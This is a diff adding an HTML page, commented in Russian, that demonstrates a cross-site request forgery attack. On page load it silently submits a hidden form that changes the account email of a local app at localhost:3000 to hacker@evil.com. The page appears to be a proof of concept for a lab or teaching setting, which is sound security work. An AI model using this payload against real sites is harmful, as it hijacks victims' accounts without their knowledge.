@@ -1,0 +1,16 @@
+<!DOCTYPE html>
+<html>
+<body>
+  <h1>Вредоносная страница</h1>
+  <p>Эта страница автоматически отправляет CSRF-атаку на уязвимое приложение</p>
+  <form action="http://localhost:3000/update-email" method="POST" id="attack-form">
+    <input type="hidden" name="email" value="hacker@evil.com">
+  </form>
+  <script>
+    // Автоматическая отправка формы при загрузке страницы
+    document.getElementById('attack-form').submit();
+  </script>
+  <p>Если вы видите эту страницу и ничего не произошло - атака не удалась.</p>
+</body>
+</html>
+
